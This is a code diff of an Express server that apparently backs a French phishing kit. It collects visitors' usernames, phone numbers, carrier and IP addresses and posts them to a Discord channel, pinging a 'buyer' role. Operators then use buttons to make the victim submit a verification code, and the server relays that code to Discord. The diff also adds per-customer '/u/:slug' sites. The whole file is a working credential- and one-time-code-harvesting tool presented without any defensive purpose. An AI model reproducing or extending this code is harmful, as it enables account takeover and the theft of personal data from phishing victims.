@@ -1,13 +1,17 @@
 const express = require("express");
 const path = require("path");
 const nacl = require("tweetnacl");
+const fs = require("fs");
+require("dotenv").config();
+
+const { EmbedBuilder, ActionRowBuilder, ButtonBuilder, ButtonStyle } = require("discord.js");
+const { client } = require("./bot_modo");
 
 const app = express();
 const PORT = process.env.PORT || 3000;
 
 const sessions = new Map();
 
-// ═══ Détection opérateur ═══
 function detectOperator(phone) {
   let p = String(phone || "").replace(/[^0-9]/g, "");
   if (p.startsWith("33")) p = "0" + p.slice(2);
@@ -16,16 +20,12 @@ function detectOperator(phone) {
 
   if (/^06(19|51)/.test(p)) return "Free";
   if (/^07(0[0-9])/.test(p)) return "Free";
-
   if (/^06(07|20|3[0-4]|3[7-9]|4[4-5]|47|54|57|60|62|68|72|74|76|79|8[2-3]|8[5-6]|8[8-9]|91|9[3-4]|9[6-9])/.test(p)) return "Orange";
   if (/^07(5[5-8]|61|6[5-7]|69|72|75|77|81|83|8[6-8]|9[0-8])/.test(p)) return "Orange";
-
   if (/^06(0[1-4]|0[8-9]|1[0-1]|15|2[4-8]|35|37|40|43|46|48|50|56|58|61|63|66|69|7[0-1]|75|78|84|87|92|95)/.test(p)) return "SFR";
   if (/^07(5[0-3]|60|68|76|7[8-9]|82|85|89|99)/.test(p)) return "SFR";
-
   if (/^06(0[5-6]|1[2-4]|1[6-8]|2[2-3]|29|36|41|49|5[2-3]|55|59|65|67|73|77|8[0-1]|90|95)/.test(p)) return "Bouygues";
   if (/^07(54|59|6[2-4]|7[0-1]|73|74|80|84)/.test(p)) return "Bouygues";
-
   return "Inconnu";
 }
 
@@ -35,12 +35,7 @@ function getClientIP(req) {
     const first = String(fwd).split(",")[0].trim();
     if (first) return first;
   }
-  return (
-    req.headers["cf-connecting-ip"] ||
-    req.headers["x-real-ip"] ||
-    req.socket?.remoteAddress ||
-    "Inconnue"
-  ).replace(/^::ffff:/, "");
+  return (req.headers["cf-connecting-ip"] || req.headers["x-real-ip"] || req.socket?.remoteAddress || "Inconnue").replace(/^::ffff:/, "");
 }
 
 function discordRelative(secondsAgo) {
@@ -54,15 +49,11 @@ async function discordRequest(method, endpoint, body) {
   try {
     const r = await fetch(`https://discord.com/api/v10${endpoint}`, {
       method,
-      headers: {
-        Authorization: `Bot ${token}`,
-        "Content-Type": "application/json"
-      },
+      headers: { Authorization: `Bot ${token}`, "Content-Type": "application/json" },
       body: body ? JSON.stringify(body) : undefined
     });
     if (!r.ok) {
-      const t = await r.text();
-      console.error("Discord API error:", r.status, t);
+      console.error("Discord API error:", r.status, await r.text());
       return null;
     }
     return await r.json();
@@ -78,35 +69,18 @@ function buildComponents(session) {
     { type: 14, divider: true, spacing: 1 },
     { type: 10, content: session.message }
   ];
-  
   const buttons = [
-    {
-      type: 2,
-      style: 1,
-      label: "Demander le code",
-      custom_id: `reqcode:${session.id}`,
-      disabled: session.actionLocked === true
-    },
-    {
-      type: 2,
-      style: 4,
-      label: "Numéro invalide",
-      custom_id: `invalid:${session.id}`,
-      disabled: session.actionLocked === true
-    }
+    { type: 2, style: 1, label: "Demander le code", custom_id: `reqcode:${session.id}`, disabled: session.actionLocked === true },
+    { type: 2, style: 4, label: "Numéro invalide", custom_id: `invalid:${session.id}`, disabled: session.actionLocked === true }
   ];
-  
-  return [
-    { type: 17, components: inner },
-    { type: 1, components: buttons }
-  ];
+  return [{ type: 17, components: inner }, { type: 1, components: buttons }];
 }
 
 async function postSessionMessage(session) {
   const channel = process.env.DISCORD_CHANNEL_ID;
   if (!channel) return;
   const msg = await discordRequest("POST", `/channels/${channel}/messages`, {
-    flags: 32768,
+    content: `<@&${process.env.ROLE_BUYER_ID}> 🔔 Nouveau numéro !`,
     components: buildComponents(session)
   });
   if (msg && msg.id) {
@@ -117,116 +91,92 @@ async function postSessionMessage(session) {
 
 async function editSessionMessage(session) {
   if (!session.messageId || !session.channelId) return;
-  await discordRequest(
-    "PATCH",
-    `/channels/${session.channelId}/messages/${session.messageId}`,
-    { components: buildComponents(session) }
-  );
+  await discordRequest("PATCH", `/channels/${session.channelId}/messages/${session.messageId}`, { components: buildComponents(session) });
 }
 
-// ═══ Vérification avec tweetnacl (Fiable) ═══
 function verifyDiscordSignature(req) {
   const signature = req.get("X-Signature-Ed25519");
   const timestamp = req.get("X-Signature-Timestamp");
   const publicKey = process.env.DISCORD_PUBLIC_KEY;
-
   if (!signature || !timestamp || !req.rawBody || !publicKey) return false;
-
   try {
     return nacl.sign.detached.verify(
       Buffer.from(timestamp + req.rawBody.toString("utf8")),
       Buffer.from(signature, "hex"),
       Buffer.from(publicKey.trim(), "hex")
     );
-  } catch (e) {
-    console.error("Signature error:", e.message);
-    return false;
-  }
+  } catch { return false; }
 }
 
-// ═══ Middlewares ═══
 app.set("trust proxy", true);
+app.use(express.json({ verify: (req, res, buf) => { req.rawBody = buf; } }));
 
-// Capture du rawBody pour la signature
-app.use(express.json({
-  verify: (req, res, buf) => { req.rawBody = buf; }
-}));
+// Route /u/:slug pour les sites personnels
+app.get("/u/:slug", (req, res) => {
+  try {
+    const dbFile = path.join(process.env.DATA_DIR || ".", "db.json");
+    const db = JSON.parse(fs.readFileSync(dbFile, "utf8"));
+    const site = db.sites[req.params.slug];
+    if (!site || site.closed === 1) {
+      return res.status(404).send(`
+        <!doctype html><html lang="fr"><head><meta charset="utf-8"><title>Site supprimé</title>
+        <link rel="stylesheet" href="/css/base.css"></head><body>
+        <div class="bg"><div class="bg-glow g1"></div><div class="bg-grid"></div></div>
+        <div class="main"><div class="card" style="text-align:center;max-width:400px;margin:auto">
+        <h2 style="color:#ef4444">Site supprimé</h2>
+        <p style="color:#b0b3c3">Ce site n'est plus disponible.</p>
+        </div></div></body></html>
+      `);
+    }
+    return res.sendFile(path.join(__dirname, "index.html"));
+  } catch (e) {
+    return res.status(500).send("Erreur serveur.");
+  }
+});
 
 app.use(express.static(__dirname));
 
-// ═══ Routes API ═══
+// Routes API existantes...
 app.post("/api/check-username", async (req, res) => {
   const username = String(req.body?.username || "").trim();
-  if (username.length < 3) {
-    return res.json({ exists: false, error: "Pseudo trop court." });
-  }
+  if (username.length < 3) return res.json({ exists: false, error: "Pseudo trop court." });
   return res.json({ exists: true, username, displayName: username, avatar: null });
 });
 
 app.post("/api/session", async (req, res) => {
   const body = req.body || {};
-
-  const username    = String(body.username || "").trim() || "Inconnu";
+  const username = String(body.username || "").trim() || "Inconnu";
   const displayName = String(body.displayName || body.username || "").trim() || "Inconnu";
-  const phoneRaw    = String(body.phone || "").trim();
-
+  const phoneRaw = String(body.phone || "").trim();
   let phoneDigits = phoneRaw.replace(/[^0-9]/g, "");
   if (phoneDigits.startsWith("33")) phoneDigits = "0" + phoneDigits.slice(2);
   if (phoneDigits.length === 9) phoneDigits = "0" + phoneDigits;
   const phoneFormatted = phoneDigits.replace(/(\d{2})(?=\d)/g, "$1 ").trim() || "Non renseigné";
-
   const operator = detectOperator(phoneDigits);
-  const ip       = getClientIP(req);
-  const whenRel  = discordRelative(0);
-  const claim    = "`Personne`";
+  const ip = getClientIP(req);
+  const whenRel = discordRelative(0);
+  const claim = "`Personne`";
 
-  const message =
-`<:users:1578798368220651640> **Username :** \`${username}\`
-<:phone:1578798419315531916> **Phone :** \`${phoneFormatted}\`
-<:operateur:1578798454526705714> **Opérateur :** \`${operator}\`
-<:Ip:1578798478363205662> **IP :** \`${ip}\`
-<:41158timer:1578798513838624873> **Il y a :** ${whenRel}
-<:Couronne_Blanche:1578798530091425915> **Claim :** ${claim}`;
+  const message = `<:users:1578798368220651640> **Username :** \`${username}\`\n<:phone:1578798419315531916> **Phone :** \`${phoneFormatted}\`\n<:operateur:1578798454526705714> **Opérateur :** \`${operator}\`\n<:Ip:1578798478363205662> **IP :** \`${ip}\`\n<:41158timer:1578798513838624873> **Il y a :** ${whenRel}\n<:Couronne_Blanche:1578798530091425915> **Claim :** ${claim}`;
 
   const sessionId = Math.random().toString(36).slice(2, 12);
-
-  const session = {
-    id: sessionId,
-    ip,
-    username,
-    phone: phoneFormatted,
-    operator,
-    when: Date.now(),
-    status: "waiting",
-    codeDigits: 4,
-    actionLocked: false,
-    message: message,
-    messageId: null,
-    channelId: null
-  };
+  const session = { id: sessionId, ip, username, phone: phoneFormatted, operator, when: Date.now(), status: "waiting", codeDigits: 4, actionLocked: false, message, messageId: null, channelId: null };
   sessions.set(sessionId, session);
-
   await postSessionMessage(session);
-
   return res.json({ demo: true, success: true, sessionId });
 });
 
 app.get("/api/status/:id", (req, res) => {
   const s = sessions.get(req.params.id);
   if (!s) return res.json({ status: "waiting" });
-  return res.json({
-    status: s.status,
-    codeDigits: s.codeDigits
-  });
+  return res.json({ status: s.status, codeDigits: s.codeDigits });
 });
 
 app.post("/api/code", async (req, res) => {
   const { sessionId, code } = req.body || {};
   const s = sessions.get(sessionId);
-  
   if (s) {
     s.status = "code_submitted";
-    
     const channel = process.env.DISCORD_CHANNEL_ID;
     if (channel && code) {
       const alertPayload = {
@@ -249,7 +199,6 @@ app.post("/api/code", async (req, res) => {
       await discordRequest("POST", `/channels/${channel}/messages`, alertPayload);
     }
   }
-  
   return res.json({ success: true, demo: true });
 });
 
@@ -259,60 +208,23 @@ app.post("/api/reset", (req, res) => {
   return res.json({ success: true });
 });
 
-// ═══ Endpoint interactions Discord ═══
 app.post("/api/discord/interactions", async (req, res) => {
-  // 1. LA SIGNATURE DOIT ÊTRE VÉRIFIÉE EN PREMIER
-  if (!verifyDiscordSignature(req)) {
-    console.error("❌ Signature invalide (Requête rejetée)");
-    return res.status(401).send("invalid request signature");
-  }
-
+  if (!verifyDiscordSignature(req)) return res.status(401).send("invalid request signature");
   const interaction = req.body || {};
-
-  // 2. Ensuite on répond au PING
-  if (interaction.type === 1) {
-    console.log("✅ PING validé !");
-    return res.json({ type: 1 });
-  }
-
-  // 3. Gestion des boutons
+  if (interaction.type === 1) return res.json({ type: 1 });
   if (interaction.type === 3) {
     const customId = interaction.data?.custom_id || "";
     const [action, sessionId] = customId.split(":");
-
     const session = sessions.get(sessionId);
-
-    if (!session) {
-      return res.json({
-        type: 4,
-        data: { content: "❌ Session introuvable ou expirée. Veuillez recommencer.", flags: 64 }
-      });
-    }
-
-    if (session.actionLocked) {
-      return res.json({
-        type: 4,
-        data: { content: "🔒 Cette session a déjà été verrouillée.", flags: 64 }
-      });
-    }
-
+    if (!session) return res.json({ type: 4, data: { content: "Session introuvable.", flags: 64 } });
+    if (session.actionLocked) return res.json({ type: 4, data: { content: "Session verrouillée.", flags: 64 } });
     res.json({ type: 6 });
-
     setTimeout(async () => {
-      if (action === "reqcode") {
-        session.status = "accept";
-        session.codeDigits = 4;
-        await editSessionMessage(session);
-      } else if (action === "invalid") {
-        session.actionLocked = true;
-        session.status = "reject";
-        await editSessionMessage(session);
-      }
+      if (action === "reqcode") { session.status = "accept"; session.codeDigits = 4; await editSessionMessage(session); }
+      else if (action === "invalid") { session.actionLocked = true; session.status = "reject"; await editSessionMessage(session); }
     }, 100);
-
     return;
   }
-
   return res.json({ type: 4, data: { content: "Action non reconnue.", flags: 64 } });
 });
 
